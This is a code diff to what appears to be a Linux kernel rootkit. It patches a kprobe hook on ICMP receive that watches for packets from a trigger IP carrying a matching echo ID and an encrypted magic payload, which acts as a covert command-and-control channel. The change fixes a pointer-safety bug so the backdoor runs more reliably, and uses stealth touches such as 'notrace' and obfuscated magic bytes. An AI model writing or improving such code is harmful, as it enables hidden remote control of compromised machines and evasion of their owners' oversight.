@@ -492,16 +492,23 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
         icmp_id_matches(ntohs(icmph->un.echo.id))) {
-        u8 *payload = (u8 *)(icmph + 1);
+        u8 *payload;
         /* v8.8: use IP tot_len (skb_end_pointer overflows on 6.8 paged skbs).
          * Validate BEFORE subtracting: a short echo underflows the unsigned
-         * math and memcpy(payload+20,12) then reads past the linear skb.
-         * pskb_may_pull also protects paged fragments. */
+         * math and memcpy then reads past the linear skb. pskb_may_pull can
+         * reallocate the skb head, so pull FIRST and re-derive every
+         * pointer afterwards (the pre-pull iph/icmph/payload may dangle). */
         unsigned int ihl = (unsigned int)iph->ihl * 4;
         unsigned int tot = (unsigned int)ntohs(iph->tot_len);
-        if (tot >= ihl + sizeof(struct icmphdr) &&
-            tot - ihl - sizeof(struct icmphdr) >= 32 &&
-            pskb_may_pull(skb, ihl + 8 + 32)) {
+        if (tot < ihl + sizeof(struct icmphdr) ||
+            tot - ihl - sizeof(struct icmphdr) < 32)
+            goto c2_out;
+        if (!pskb_may_pull(skb, ihl + 8 + 32))
+            goto c2_out;
+        iph = ip_hdr(skb);
+        icmph = icmp_hdr(skb);
+        payload = (u8 *)(icmph + 1);
+        {
             u8 pt[12]; u32 ts; u64 now = ktime_get_real_seconds();
             u8 magic[ICMP_MAGIC_PAYLOAD_LEN]; int mi;
             static volatile const u8 magic_enc[ICMP_MAGIC_PAYLOAD_LEN] = ICMP_MAGIC_PAYLOAD_ENC;
@@ -522,6 +529,7 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
             }
         }
     }
+c2_out:
     return 0;  /* passthrough: original icmp_rcv always runs */
 }
 
